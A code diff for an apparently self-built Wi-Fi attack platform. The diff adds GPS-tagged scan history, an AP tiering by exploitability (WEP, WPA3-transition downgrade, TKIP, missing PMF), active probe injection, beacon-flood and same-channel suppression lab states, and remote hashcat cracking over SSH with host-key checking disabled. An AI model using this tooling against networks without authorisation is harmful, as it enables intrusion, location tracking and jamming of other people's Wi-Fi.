@@ -9,6 +9,7 @@ FastAPI + 内嵌 Web UI，绑定 0.0.0.0:8000
 """
 
 import csv
+import random
 import subprocess
 import threading
 import itertools
@@ -18,11 +19,26 @@ import os
 import re
 import select
 import uuid
+import socket
 from pathlib import Path
-from fastapi import FastAPI, UploadFile, File, HTTPException
+from urllib.parse import parse_qsl
+from datetime import datetime, timezone
+from fastapi import FastAPI, UploadFile, File, HTTPException, Request
 from fastapi.responses import HTMLResponse, FileResponse
 from pydantic import BaseModel
-from typing import Optional, List, Dict, Any
+from typing import Optional, List, Dict, Any, Tuple
+from gps import service as gps_service
+from gps.router import router as gps_router
+from gps.models import LocationModel
+
+# 页面与扫描记录统一按东八区显示；即使 Pi 的系统时区仍是 UTC，
+# Python 的 localtime/strftime 也会按 Asia/Shanghai 输出。
+APP_TIMEZONE = os.environ.get("AIRWAVE_TZ", "Asia/Shanghai")
+os.environ["TZ"] = APP_TIMEZONE
+try:
+    time.tzset()
+except (AttributeError, OSError):
+    pass
 
 # ============================================================
 # 配置与存储
@@ -37,6 +53,11 @@ SCANS_DIR.mkdir(exist_ok=True)
 LIBRARY_DIR = BASE_DIR / "library"
 LIBRARY_DIR.mkdir(exist_ok=True)
 LIBRARY_FILE = LIBRARY_DIR / "wifi_library.json"
+GPS_STATE_LOCK = threading.RLock()
+gps_runtime = gps_service.configure(LIBRARY_DIR, GPS_STATE_LOCK)
+LOCATION_FILE = gps_runtime.storage.location_file
+LOCATION_SOURCES_FILE = gps_runtime.storage.sources_file
+LOCATION_EVENT_FILE = gps_runtime.storage.event_file
 FONTS_DIR = BASE_DIR / "fonts"
 library_lock = threading.Lock()
 
@@ -45,6 +66,8 @@ DEFAULT_CONFIG = {
     "windows_user": "",
     "windows_password": "",
     "windows_port": 22,
+    "windows_host_alt": "",
+    "windows_port_alt": 6666,
     "hashcat_path": "C:\\Users\\7950x\\Desktop\\software i like\\AirWave\\hashcat-6.2.6\\hashcat.exe",
     "hashcat_mask": "?d?d?d?d?d?d?d?d",
     "hashcat_mode": "22000",
@@ -70,8 +93,15 @@ def load_config() -> dict:
     return DEFAULT_CONFIG.copy()
 
 
+def _atomic_write_json(path: Path, data: Any, indent: int = 2):
+    """先写临时文件再原子替换，避免进程被 kill 时留下 0 字节/半截 JSON。"""
+    tmp = path.with_name(path.name + ".tmp")
+    tmp.write_text(json.dumps(data, ensure_ascii=False, indent=indent), encoding="utf-8")
+    os.replace(tmp, path)
+
+
 def save_config(cfg: dict):
-    CONFIG_FILE.write_text(json.dumps(cfg, indent=2, ensure_ascii=False), encoding="utf-8")
+    _atomic_write_json(CONFIG_FILE, cfg, 2)
 
 
 def load_known() -> list:
@@ -84,7 +114,7 @@ def load_known() -> list:
 
 
 def save_known(lst: list):
-    KNOWN_FILE.write_text(json.dumps(lst, indent=2, ensure_ascii=False), encoding="utf-8")
+    _atomic_write_json(KNOWN_FILE, lst, 2)
 
 
 # ---- WiFi 资源库（永久记录每个 AP 的扫描历史与见过的客户端） ----
@@ -107,9 +137,41 @@ def load_library() -> dict:
 
 
 def save_library(lib: dict):
-    tmp = LIBRARY_FILE.with_suffix(".tmp")
-    tmp.write_text(json.dumps(lib, ensure_ascii=False, indent=1), encoding="utf-8")
-    os.replace(tmp, LIBRARY_FILE)
+    _atomic_write_json(LIBRARY_FILE, lib, 1)
+
+
+def backfill_vendor_labels() -> dict:
+    """补历史库：OUI 可解析但 vendor 为空的记录回填厂商，并按新口径重算类型标签。人工标记不覆盖。"""
+    lib = load_library()
+    now_str = time.strftime("%Y-%m-%d %H:%M:%S")
+    changed = False
+    for key, rec in lib["aps"].items():
+        if not isinstance(rec, dict):
+            continue
+        if not str(rec.get("vendor") or "").strip():
+            v = lookup_mac_vendor(key)
+            if v:
+                rec["vendor"] = v
+                changed = True
+        old_label = rec.get("device_type_label", "")
+        _apply_ap_type(rec, now_str)
+        if rec.get("device_type_label", "") != old_label:
+            changed = True
+    for key, rec in lib["devices"].items():
+        if not isinstance(rec, dict):
+            continue
+        if not str(rec.get("vendor") or "").strip():
+            v = lookup_mac_vendor(key)
+            if v:
+                rec["vendor"] = v
+                changed = True
+        old_label = rec.get("device_type_label", "")
+        _apply_device_type(rec, now_str)
+        if rec.get("device_type_label", "") != old_label:
+            changed = True
+    if changed:
+        save_library(lib)
+    return {"aps": len(lib["aps"]), "devices": len(lib["devices"]), "changed": changed}
 
 
 def _probe_list(raw) -> list:
@@ -217,6 +279,10 @@ def _classify_device(d: dict) -> dict:
     evidence = []
 
     def result(kind, label, confidence, reason):
+        if kind not in ("unknown", "unknown_ap"):
+            brand = vendor_brand(str(d.get("vendor") or ""))
+            if brand and brand.lower() not in label.lower():
+                label = label + " · " + brand
         if reason:
             evidence.append(reason)
         return {
@@ -299,6 +365,10 @@ def _classify_ap(rec: dict) -> dict:
     evidence = []
 
     def result(kind, label, confidence, reason):
+        if kind not in ("unknown", "unknown_ap"):
+            brand = vendor_brand(str(rec.get("vendor") or ""))
+            if brand and brand.lower() not in label.lower():
+                label = label + " · " + brand
         if reason:
             evidence.append(reason)
         return {
@@ -535,7 +605,8 @@ def record_scan_to_library(aps: list, started_at: float, duration: int, stations
             for f, default in (("frequency", 0), ("auth_mode", ""), ("privacy", ""), ("cipher", ""),
                                ("authentication", ""), ("vendor", ""), ("type", "WIFI"),
                                ("best_rssi", None), ("last_rssi", None), ("beacons", 0), ("ivs", 0),
-                               ("lan_ip", ""), ("key", ""), ("speed", "")):
+                               ("lan_ip", ""), ("key", ""), ("speed", ""), ("protocol", ""), ("pmf", ""),
+                               ("pmf_required", None), ("pmf_capable", None), ("ht", None), ("vht", None), ("erp", None), ("he", None), ("eht", None)):
                 rec.setdefault(f, default)
             rec["essid"] = ap.get("essid") or rec.get("essid", "")
             rec["channel"] = str(ap.get("channel") or rec.get("channel", ""))
@@ -546,6 +617,11 @@ def record_scan_to_library(aps: list, started_at: float, duration: int, stations
             rec["auth_mode"] = ap.get("auth_mode") or rec.get("auth_mode", "") or build_auth_mode(rec["privacy"], rec["cipher"], rec["authentication"])
             rec["vendor"] = ap.get("vendor") or rec.get("vendor", "") or lookup_mac_vendor(bssid)
             rec["speed"] = ap.get("speed") or rec.get("speed", "")
+            rec["protocol"] = ap.get("protocol") or rec.get("protocol", "")
+            rec["pmf"] = ap.get("pmf") or rec.get("pmf", "")
+            for f in ("pmf_required", "pmf_capable", "ht", "vht", "erp", "he", "eht"):
+                if ap.get(f) is not None:
+                    rec[f] = ap.get(f)
             rec["lan_ip"] = ap.get("lan_ip") or rec.get("lan_ip", "")
             rec["key"] = ap.get("key") or rec.get("key", "")
             rec["beacons"] = max(int(rec.get("beacons", 0) or 0), int(ap.get("beacons", 0) or 0))
@@ -604,10 +680,15 @@ def record_scan_to_library(aps: list, started_at: float, duration: int, stations
                     crec["packets"] = max(int(crec.get("packets", 0) or 0), int(c.get("packets", 0) or 0))
                 crec["is_random"] = bool(c.get("is_random", crec.get("is_random", False)))
                 rec["clients"][mac] = crec
+            loc, _, _ = gps_service.effective_scan_location()
             rec["scans"].append({"at": started_str, "duration": max(1, int(duration)),
                                  "rssi": rssi, "channel": rec["channel"], "frequency": rec["frequency"],
                                  "auth_mode": rec["auth_mode"],
-                                 "lat": None, "lon": None, "alt": None, "accuracy": None,
+                                 "lat": loc.get("lat"), "lon": loc.get("lon"),
+                                 "alt": loc.get("alt"), "accuracy": loc.get("accuracy"),
+                                 "gps_ts": loc.get("ts"),
+                                 "gps_received_ts": loc.get("received_ts"),
+                                 "gps_source": loc.get("source"),
                                  "client_count": len(cl_macs), "clients": cl_macs[:50]})
             rec["scans"] = rec["scans"][-200:]
 
@@ -733,23 +814,66 @@ def merge_library(other: dict):
         save_library(lib)
 
 
+def _endpoint_candidates(cfg: dict) -> List[tuple]:
+    cands: List[tuple] = []
+    h = (cfg.get("windows_host") or "").strip()
+    p = str(cfg.get("windows_port") or 22)
+    if h:
+        cands.append((h, p))
+    h2 = (cfg.get("windows_host_alt") or "").strip()
+    p2 = str(cfg.get("windows_port_alt") or 22)
+    if h2 and (h2, p2) not in cands:
+        cands.append((h2, p2))
+    return cands
+
+
+def _probe_tcp(host: str, port: str, timeout: float = 2.5) -> bool:
+    try:
+        s = socket.create_connection((host, int(port)), timeout=timeout)
+        s.close()
+        return True
+    except Exception:
+        return False
+
+
+# 计算节点双通路：主地址（局域网直连）优先，备用地址（公网 DNAT 直连 FTW SSH）兜底。
+# 每次调用前做一次轻量 TCP 探测，60 秒内复用结论，避免逐条命令都重探。
+_ENDPOINT_CACHE = {"ep": None, "ts": 0.0}
+
+
+def resolve_endpoint(cfg: dict) -> tuple:
+    now = time.time()
+    cached = _ENDPOINT_CACHE["ep"]
+    if cached and now - _ENDPOINT_CACHE["ts"] < 60:
+        return cached
+    cands = _endpoint_candidates(cfg)
+    chosen = cands[0] if cands else ("", "22")
+    for ep in cands:
+        if _probe_tcp(*ep):
+            chosen = ep
+            break
+    _ENDPOINT_CACHE["ep"] = chosen
+    _ENDPOINT_CACHE["ts"] = now
+    return chosen
+
+
 def ssh_cmd(cfg: dict) -> list:
-    """构造 SSH 命令前缀，有密码用 sshpass，无密码用免密"""
-    base = ["ssh", "-o", "ConnectTimeout=10", "-o", "StrictHostKeyChecking=no"]
+    """构造 SSH 命令前缀；有密码用 sshpass，无密码免密；自动选可达通路。"""
+    base = ["ssh", "-o", "ConnectTimeout=10", "-o", "StrictHostKeyChecking=no", "-o", "BatchMode=yes"]
     pwd = cfg.get("windows_password", "").strip()
     if pwd:
         base = ["sshpass", "-p", pwd] + base
-    port = str(cfg.get("windows_port", 22))
-    return base + ["-p", port, f"{cfg['windows_user']}@{cfg['windows_host']}"]
+    host, port = resolve_endpoint(cfg)
+    return base + ["-p", port, f"{cfg['windows_user']}@{host}"]
 
 
 def scp_cmd(cfg: dict) -> list:
-    """构造 SCP 命令前缀"""
-    base = ["scp", "-o", "ConnectTimeout=10", "-o", "StrictHostKeyChecking=no"]
+    """构造 SCP 命令前缀；端口随当前可达通路。"""
+    base = ["scp", "-o", "ConnectTimeout=10", "-o", "StrictHostKeyChecking=no", "-o", "BatchMode=yes"]
     pwd = cfg.get("windows_password", "").strip()
     if pwd:
         base = ["sshpass", "-p", pwd] + base
-    port = str(cfg.get("windows_port", 22))
+    _host, port = resolve_endpoint(cfg)
     return base + ["-P", port]
 
 
@@ -933,12 +1057,34 @@ def run_hashcat_stream(cfg: dict, ps_inner: str, timeout: int = 1800) -> str:
 # ============================================================
 scan_state: Dict[str, Any] = {"status": "idle", "aps": [], "unassociated": [], "started_at": None, "duration": 0}
 attack_state: Dict[str, Any] = {"status": "idle", "log": [], "result": None, "target": None}
+probe_state: Dict[str, Any] = {"status": "idle", "started_at": None, "finished_at": None,
+                                "targets": [], "channels": [], "responses": [],
+                                "sent": 0, "error": ""}
+lab_state: Dict[str, Any] = {"status": "idle", "started_at": None, "finished_at": None,
+                             "target": None, "seconds": 0, "frames": [], "events": [],
+                             "summary": {}, "error": ""}
+# 同信道压制评估：独立状态，避免和普通实验室任务互相覆盖。
+assess_state: Dict[str, Any] = {"status": "idle", "mode": "assess",
+                                "phase": "idle", "channel": 0,
+                                "target": {}, "seconds": 0,
+                                "progress": 0, "elapsed": 0,
+                                "baseline": {}, "during": {}, "after": {},
+                                "verdict": "", "loss_pct": None, "error": ""}
+assess_cancel_event = threading.Event()
+assess_proc = None
+# Beacon Flood 等长时间任务需要可中断；停止时先置事件，再终止 helper。
+lab_cancel_event = threading.Event()
+lab_active_proc = None
+phy_state: Dict[str, Any] = {"status": "idle", "started_at": None, "finished_at": None,
+                             "channel": 36, "frames": 300, "results": [],
+                             "current": "", "error": "", "progress_path": ""}
 ACTIVE_ATTACK_STATES = {
     "starting", "scanning_clients", "capturing", "converting",
     "uploading", "cracking",
 }
-state_lock = threading.Lock()
+state_lock = GPS_STATE_LOCK
 scan_stop_flag = False
+
 
 # OUI 厂商数据库
 _oui_db = {}
@@ -964,6 +1110,89 @@ def lookup_mac_vendor(mac: str) -> str:
         return ""
     oui = mac.replace(":", "").replace("-", "")[:6].upper()
     return _oui_db.get(oui, "")
+
+
+# OUI 注册名 → 品牌短名；未命中时取注册名首段并去掉公司后缀
+_VENDOR_BRAND = [
+    (("apple",), "Apple"),
+    (("samsung",), "三星"),
+    (("xiaomi", "redmi", "beijing xiaomi mobile", "xiaomi communications"), "小米"),
+    (("huawei", "huawei device", "huawei technologies", "huawei digital"), "华为"),
+    (("honor", "honor device"), "荣耀"),
+    (("oppo", "guangdong oppo", "oppo mobile"), "OPPO"),
+    (("vivo", "guangdong vivo"), "vivo"),
+    (("oneplus", "shanghai oneplus"), "一加"),
+    (("realme",), "realme"),
+    (("motorola", "lenovo motorola"), "摩托罗拉"),
+    (("nokia", "nokia corporation"), "诺基亚"),
+    (("sony", "sony interactive"), "索尼"),
+    (("intel",), "Intel"),
+    (("dell",), "戴尔"),
+    (("lenovo", "beijing lenovo"), "联想"),
+    (("asus", "asus computer"), "华硕"),
+    (("acer", "acer incorporated"), "宏碁"),
+    (("msi", "micro-star"), "微星"),
+    (("tp-link", "tplink", "tp-link technologies"), "TP-Link"),
+    (("netgear",), "网件"),
+    (("tenda", "shenzhen tenda"), "腾达"),
+    (("mercury", "mercury communication"), "水星"),
+    (("d-link", "dlink", "d-link corporation"), "D-Link"),
+    (("h3c", "new h3c"), "H3C"),
+    (("ruijie", "ruijie networks"), "锐捷"),
+    (("ubiquiti", "ubiquiti networks"), "Ubiquiti"),
+    (("aruba", "aruba networks"), "Aruba"),
+    (("ruckus", "ruckus wireless"), "Ruckus"),
+    (("cisco", "cisco systems"), "思科"),
+    (("mikrotik", "mikrotikls"), "MikroTik"),
+    (("zte", "zte corporation"), "中兴"),
+    (("fiberhome", "wuhan fiberhome"), "烽火"),
+    (("espressif", "espressif inc"), "乐鑫 ESP"),
+    (("bouffalo", "bouffalo lab"), "博流"),
+    (("tuya", "tuya smart", "smartlife"), "涂鸦"),
+    (("yeelight", "yeelink", "yeelight technology"), "Yeelight"),
+    (("midea", "guangdong midea"), "美的"),
+    (("gree", "gree electric"), "格力"),
+    (("haier", "haier smart"), "海尔"),
+    (("hisense", "qingdao hisense"), "海信"),
+    (("raspberry pi", "raspberry pi trading"), "树莓派"),
+    (("synology",), "群晖"),
+    (("qnap", "qnap systems"), "威联通"),
+    (("sonos",), "Sonos"),
+    (("bose", "bose corporation"), "Bose"),
+    (("harman", "harman international", "harman kardon"), "哈曼"),
+    (("jbl", "jbl enterprise"), "JBL"),
+    (("nintendo", "nintendo co"), "任天堂"),
+    (("hikvision", "hangzhou hikvision"), "海康威视"),
+    (("dahua", "zhejiang dahua"), "大华"),
+    (("ezviz", "hangzhou ezviz software"), "萤石"),
+    (("reolink", "shenzhen reolink"), "Reolink"),
+    (("brother", "brother industries"), "Brother"),
+    (("epson", "seiko epson"), "爱普生"),
+    (("canon", "canon inc"), "佳能"),
+    (("xerox", "xerox corporation"), "施乐"),
+    (("mediatek", "mediatek inc"), "联发科"),
+]
+
+_VENDOR_TAIL = re.compile(
+    r",?\s*(ltd|llc|co\.?|corporation|corp|inc\.?|technology|technologies|electronics|electronic|"
+    r"software|communication|communications|device|devices|international|gmbh|s\.a\.?|pvt\.?|private)\.?\s*$",
+    re.I,
+)
+
+
+def vendor_brand(vendor: str) -> str:
+    """把 OUI 注册名压成品牌短名；未命中时返回注册名首段（去后缀），空串表示无厂商信息。"""
+    v = (vendor or "").lower().strip()
+    if not v:
+        return ""
+    for keys, brand in _VENDOR_BRAND:
+        for k in keys:
+            if re.search(r"\b" + re.escape(k) + r"\b", v):
+                return brand
+    name = _VENDOR_TAIL.sub("", v).strip().split(",")[0].strip()
+    if not name:
+        return ""
+    return " ".join(w.capitalize() for w in name.split())
 
 def is_random_mac(mac: str) -> bool:
     try:
@@ -1011,6 +1240,45 @@ def build_auth_mode(privacy: str, cipher: str, authentication: str) -> str:
         return "[OPEN]"
     parts = [x.replace(" ", "-") for x in (p, a, c) if x]
     return "[" + "-".join(parts) + "]"
+
+
+# ---- 可利用漏洞分层（与离线 exploitable 报告口径一致；互斥，同一 AP 只归一个主层）----
+# A0 已破解（攻击后状态，置于最前）；A1 WEP；B1 WPA3 过渡；B2 TKIP；C1 仅无 PMF；D 无标记；X OPEN 另题
+AP_TIER_LABELS = {
+    "A0_CRACKED": "A0 · 已破解（口令已验证）",
+    "A1_WEP": "A1 · WEP 可离线破解",
+    "B1_WPA3过渡": "B1 · WPA3 过渡可降级",
+    "B2_TKIP": "B2 · TKIP 旧套件",
+    "C1_仅无PMF": "C1 · 仅无 PMF",
+    "D_无标记": "D · 无已知标记",
+    "X_OPEN": "X · OPEN 无加密（另题）",
+}
+
+
+def classify_ap_tier(ap: dict, known_bssids: set) -> str:
+    """按离线报告的互斥优先级给单个 AP 分层。口径：OPEN > WEP > WPA3过渡 > TKIP > 仅无PMF > D。"""
+    am = (ap.get("auth_mode") or "").upper()
+    cipher = (ap.get("cipher") or "")
+    privacy = (ap.get("privacy") or "")
+    bssid = (ap.get("bssid") or "").lower()
+    if bssid in known_bssids:
+        return "A0_CRACKED"
+    is_open = privacy == "OPN" or "[OPEN]" in am
+    is_wep = "WEP" in am or cipher == "WEP"
+    tkip = "TKIP" in am or "TKIP" in cipher
+    transition = ("SAE" in am and "PSK" in am)
+    pmf_off = (ap.get("pmf_required") is False) and "SAE" not in am
+    if is_open:
+        return "X_OPEN"
+    if is_wep:
+        return "A1_WEP"
+    if transition:
+        return "B1_WPA3过渡"
+    if tkip:
+        return "B2_TKIP"
+    if pmf_off:
+        return "C1_仅无PMF"
+    return "D_无标记"
 
 
 def parse_csv_line(line: str) -> List[str]:
@@ -1062,6 +1330,10 @@ def parse_airodump_csv(csv_file: str):
                         return int(str(v).strip())
                     except Exception:
                         return d
+                # airodump 会给“只见到非 beacon 帧、没测到信号”的条目写 PWR=-1 且 0 个 beacon，
+                # 这类占位行不是真实 AP（无 ESSID、channel 可能是 -1），直接丢弃，避免列表出现假条目
+                if pwr == -1 and _int_or(parts[9] if len(parts) > 9 else 0) == 0:
+                    continue
                 aps.append({
                     "bssid": bssid, "essid": essid,
                     "channel": channel, "frequency": channel_to_frequency(channel),
@@ -1118,6 +1390,203 @@ def parse_airodump_csv(csv_file: str):
                 "is_random": is_random_mac(sta_mac),
             })
     return aps, stations
+
+
+# ---- AP 协议 / PMF 检测（从 airodump 的 pcap 离线解析 Beacon / Probe Response） ----
+def _bool_field(v: str):
+    v = (v or "").strip().lower()
+    if v in ("true", "1", "yes"):
+        return True
+    if v in ("false", "0", "no"):
+        return False
+    return None
+
+
+def _pcap_beacon_ies(pcap_file: str):
+    """最小 pcap/radiotap 解析：只取 Beacon/Probe Response 的 IE。
+
+    tshark 4.6.6 没有 wlan.he.capabilities 字段，这里补 HE Capabilities
+    （扩展 IE 255 + ext id 35），同时读 RSN 的 MFPR/MFPC 位。
+    """
+    import struct
+    out = {}
+    try:
+        with open(pcap_file, "rb") as f:
+            hdr = f.read(24)
+            if len(hdr) < 24:
+                return out
+            if struct.unpack("<I", hdr[:4])[0] == 0xa1b2c3d4:
+                endian = "<"
+            elif struct.unpack(">I", hdr[:4])[0] == 0xa1b2c3d4:
+                endian = ">"
+            else:
+                return out
+            linktype = struct.unpack(endian + "I", hdr[20:24])[0]
+            while True:
+                rh = f.read(16)
+                if len(rh) < 16:
+                    break
+                incl_len = struct.unpack(endian + "I", rh[8:12])[0]
+                data = f.read(incl_len)
+                if len(data) < incl_len:
+                    break
+                if linktype == 127:
+                    if len(data) < 4:
+                        continue
+                    rlen = struct.unpack("<H", data[2:4])[0]
+                    frame = data[rlen:]
+                elif linktype == 105:
+                    frame = data
+                else:
+                    continue
+                if len(frame) < 36:
+                    continue
+                fc = struct.unpack("<H", frame[0:2])[0]
+                ftype = (fc >> 2) & 3
+                subtype = (fc >> 4) & 0xf
+                if ftype != 0 or subtype not in (5, 8):
+                    continue
+                bssid = frame[16:22].hex(":")
+                ies = frame[36:]
+                i = 0
+                ht = vht = erp = he = eht = False
+                mfpr = mfpc = False
+                while i + 2 <= len(ies):
+                    tid = ies[i]
+                    ln = ies[i + 1]
+                    val = ies[i + 2:i + 2 + ln]
+                    i += 2 + ln
+                    if tid == 42:
+                        erp = True
+                    elif tid == 45:
+                        ht = True
+                    elif tid == 191:
+                        vht = True
+                    elif tid == 255 and val and val[0] == 35:
+                        he = True
+                    elif tid == 255 and val and val[0] == 108:
+                        eht = True
+                    elif tid == 48 and len(val) >= 8:
+                        # version(2) + group(4) + pairwise count(2)
+                        try:
+                            pos = 2 + 4
+                            pc = struct.unpack("<H", val[pos:pos + 2])[0]
+                            pos += 2 + 4 * pc
+                            ac = struct.unpack("<H", val[pos:pos + 2])[0]
+                            pos += 2 + 4 * ac
+                            caps = struct.unpack("<H", val[pos:pos + 2])[0]
+                            mfpc = bool(caps & 0x0040)
+                            mfpr = bool(caps & 0x0080)
+                        except Exception:
+                            pass
+                out[bssid] = {"ht": ht, "vht": vht, "erp": erp, "he": he, "eht": eht,
+                              "mfpr": mfpr, "mfpc": mfpc}
+    except Exception:
+        return out
+    return out
+
+
+def enrich_ap_security(aps, pcap_file: str):
+    """给 AP 列表补 802.11 协议代际和 PMF 状态。
+
+    tshark 4.6 的字段：
+      wlan.rsn.capabilities.mfpr / mfpc  -> PMF required / capable
+      wlan.ht.capabilities              -> 802.11n
+      wlan.vht.capabilities             -> 802.11ac
+      wlan.tag.number=42                -> ERP（2.4G 的 802.11g）
+    802.11ax 由 raw IE 的 HE Capabilities（ext id 35）补充判断。
+    """
+    if not aps or not os.path.exists(pcap_file):
+        return
+    raw_map = _pcap_beacon_ies(pcap_file)
+    try:
+        r = subprocess.run(
+            ["tshark", "-r", pcap_file, "-Y",
+             "wlan.fc.type_subtype == 8 || wlan.fc.type_subtype == 5",
+             "-T", "fields",
+             "-e", "wlan.bssid",
+             "-e", "wlan.ssid",
+             "-e", "wlan.rsn.capabilities.mfpr",
+             "-e", "wlan.rsn.capabilities.mfpc",
+             "-e", "wlan.ht.capabilities",
+             "-e", "wlan.vht.capabilities",
+             "-e", "wlan.tag.number"],
+            capture_output=True, text=True, timeout=20,
+        )
+        rows = (r.stdout or "").splitlines()
+    except Exception:
+        rows = []
+    by_bssid = {}
+    for line in rows:
+        cols = line.split("\t")
+        if len(cols) < 7:
+            continue
+        bssid = (cols[0] or "").strip().lower()
+        if not bssid:
+            continue
+        mfpr = _bool_field(cols[2])
+        mfpc = _bool_field(cols[3])
+        ht = bool((cols[4] or "").strip())
+        vht = bool((cols[5] or "").strip())
+        tags = set(x.strip() for x in (cols[6] or "").split(",") if x.strip())
+        erp = "42" in tags
+        # 新 Beacon 覆盖旧值；同一 BSSID 多帧时结果一致
+        by_bssid[bssid] = (mfpr, mfpc, ht, vht, erp)
+    for bssid, rv in raw_map.items():
+        if bssid not in by_bssid:
+            by_bssid[bssid] = (rv.get("mfpr"), rv.get("mfpc"), rv.get("ht"),
+                               rv.get("vht"), rv.get("erp"))
+    if not by_bssid:
+        return
+    for ap in aps:
+        key = (ap.get("bssid") or "").strip().lower()
+        if key not in by_bssid:
+            continue
+        mfpr, mfpc, ht, vht, erp = by_bssid[key]
+        raw = raw_map.get(key, {})
+        if mfpr is None and "mfpr" in raw:
+            mfpr = raw.get("mfpr")
+        if mfpc is None and "mfpc" in raw:
+            mfpc = raw.get("mfpc")
+        ht = bool(ht or raw.get("ht"))
+        vht = bool(vht or raw.get("vht"))
+        erp = bool(erp or raw.get("erp"))
+        he = bool(raw.get("he"))
+        eht = bool(raw.get("eht"))
+        if mfpr:
+            ap["pmf"] = "required"
+        elif mfpc:
+            ap["pmf"] = "capable"
+        elif mfpr is False and mfpc is False:
+            ap["pmf"] = "none"
+        else:
+            ap["pmf"] = "unknown"
+        ap["pmf_required"] = bool(mfpr)
+        ap["pmf_capable"] = bool(mfpc)
+        ap["ht"] = ht
+        ap["vht"] = vht
+        ap["erp"] = erp
+        ap["he"] = he
+        ap["eht"] = eht
+        ch = str(ap.get("channel") or "")
+        try:
+            chn = int(ch)
+        except Exception:
+            chn = 0
+        if eht:
+            ap["protocol"] = "802.11be"
+        elif he:
+            ap["protocol"] = "802.11ax"
+        elif vht:
+            ap["protocol"] = "802.11ac"
+        elif ht:
+            ap["protocol"] = "802.11n"
+        elif 1 <= chn <= 14:
+            ap["protocol"] = "802.11g" if erp else "802.11b"
+        elif chn >= 32:
+            ap["protocol"] = "802.11a"
+        else:
+            ap["protocol"] = ""
 
 
 # ---- WPS 检测（对 airodump 同时输出的 pcap 跑 wash 离线解析） ----
@@ -1223,8 +1692,505 @@ def stop_background_scan(wait_timeout: float = 5.0):
             scan_state["status"] = "stopped"
 
 
+def run_active_probe(ssids: List[str], dwell: float = 0.45):
+    """后台执行主动 Probe：逐信道发 Probe Request，回收 Probe Response。
+
+    主进程不以 root 运行，所以真正的 raw socket 注入交给 active_probe.py，
+    通过 sudo -n 调用；结果以一行 JSON 回传。
+    """
+    global probe_state
+    started = time.time()
+    try:
+        config = load_config()
+        mon = ensure_monitor(config)
+        if not os.path.exists(f"/sys/class/net/{mon}"):
+            raise RuntimeError(f"monitor 接口 {mon} 不存在，请先用启动向导创建")
+        with state_lock:
+            probe_state["status"] = "running"
+        helper = str(BASE_DIR / "active_probe.py")
+        if not os.path.exists(helper):
+            raise RuntimeError("缺少 active_probe.py，请先同步后端文件")
+        cmd = ["sudo", "-n", "python3", helper, "--iface", mon,
+               "--dwell", str(max(0.2, min(1.5, float(dwell)))),
+               "--rounds", "4"]
+        for s in ssids[:8]:
+            cmd += ["--ssid", s]
+        r = subprocess.run(cmd, capture_output=True, text=True, timeout=150)
+        payload = None
+        for line in reversed((r.stdout or "").splitlines()):
+            line = line.strip()
+            if line.startswith("{"):
+                try:
+                    payload = json.loads(line)
+                    break
+                except Exception:
+                    continue
+        if not payload:
+            detail = (r.stderr or r.stdout or "主动 Probe 没有返回结果").strip()
+            raise RuntimeError(detail[:300])
+        payload["status"] = "done" if payload.get("ok") else "error"
+        payload["finished_at"] = time.time()
+        payload["elapsed"] = round(payload["finished_at"] - started, 1)
+        with state_lock:
+            probe_state = payload
+    except Exception as e:
+        with state_lock:
+            probe_state = {"status": "error", "started_at": started, "finished_at": time.time(),
+                           "elapsed": round(time.time() - started, 1), "targets": ssids,
+                           "channels": [], "dfs": [], "responses": [], "sent": 0,
+                           "error": str(e)[:300]}
+
+
+def run_phy_width_test(channel: int, frames: int):
+    """F05/F06：切换 HT/VHT 带宽并发固定帧数，记录实际 width/center 与 pps。"""
+    global phy_state
+    started = time.time()
+    progress_path = str(BASE_DIR / "phy_test_progress.json")
+    try:
+        config = load_config()
+        mon = ensure_monitor(config)
+        if not os.path.exists(f"/sys/class/net/{mon}"):
+            raise RuntimeError(f"monitor 接口 {mon} 不存在，请先用启动向导创建")
+        helper = str(BASE_DIR / "phy_width_test.py")
+        if not os.path.exists(helper):
+            raise RuntimeError("缺少 phy_width_test.py，请先同步后端文件")
+        with state_lock:
+            phy_state = {"status": "running", "started_at": started, "finished_at": None,
+                         "channel": channel, "frames": frames, "results": [],
+                         "current": "", "error": "", "progress_path": progress_path}
+        cmd = ["sudo", "-n", "python3", helper, "--iface", mon,
+               "--channel", str(channel), "--frames", str(frames),
+               "--progress", progress_path]
+        r = subprocess.run(cmd, capture_output=True, text=True, timeout=120)
+        payload = None
+        for line in reversed((r.stdout or "").splitlines()):
+            line = line.strip()
+            if line.startswith("{"):
+                try:
+                    payload = json.loads(line)
+                    if "results" in payload:
+                        break
+                except Exception:
+                    continue
+        if not payload:
+            detail = (r.stderr or r.stdout or "PHY 测试没有返回结果").strip()
+            raise RuntimeError(detail[:300])
+        payload["status"] = "done" if payload.get("ok") else "mismatch"
+        payload["finished_at"] = time.time()
+        payload["elapsed"] = round(payload["finished_at"] - started, 1)
+        payload["channel"] = channel
+        payload["frames"] = frames
+        with state_lock:
+            phy_state = payload
+    except Exception as e:
+        with state_lock:
+            phy_state = {"status": "error", "started_at": started, "finished_at": time.time(),
+                         "elapsed": round(time.time() - started, 1),
+                         "channel": channel, "frames": frames, "results": [],
+                         "current": "", "error": str(e)[:300], "progress_path": progress_path}
+
+
 def new_scan_id() -> str:
     return time.strftime("%Y%m%d_%H%M%S") + "_" + uuid.uuid4().hex[:6]
+
+
+# ---- 实验室：无凭据帧被动观测 ----
+LAB_FRAME_NAMES = {
+    (0, 0): "Association Request", (0, 1): "Association Response",
+    (0, 2): "Reassociation Request", (0, 3): "Reassociation Response",
+    (0, 4): "Probe Request", (0, 5): "Probe Response",
+    (0, 8): "Beacon", (0, 9): "ATIM", (0, 10): "Disassociation",
+    (0, 11): "Authentication", (0, 12): "Deauthentication",
+    (0, 13): "Action",
+    (1, 2): "Trigger", (1, 3): "Tack", (1, 4): "Beamforming Report Poll",
+    (1, 5): "VHT NDP Announcement", (1, 6): "Control Wrapper",
+    (1, 7): "Reserved Control", (1, 8): "BAR", (1, 9): "BA", (1, 10): "PS-Poll",
+    (1, 11): "RTS", (1, 12): "CTS", (1, 13): "ACK",
+    (1, 14): "CF-End", (1, 15): "CF-End + CF-ACK",
+    (2, 0): "Data", (2, 1): "Data + CF-ACK", (2, 2): "Data + CF-Poll",
+    (2, 3): "Data + CF-ACK + CF-Poll", (2, 4): "Null", (2, 5): "CF-ACK",
+    (2, 6): "CF-Poll", (2, 7): "CF-ACK + CF-Poll", (2, 8): "QoS Data",
+    (2, 9): "QoS Data + CF-ACK", (2, 10): "QoS Data + CF-Poll",
+    (2, 11): "QoS Data + CF-ACK + CF-Poll", (2, 12): "QoS Null",
+    (2, 13): "QoS CF-Poll", (2, 14): "QoS CF-ACK + CF-Poll",
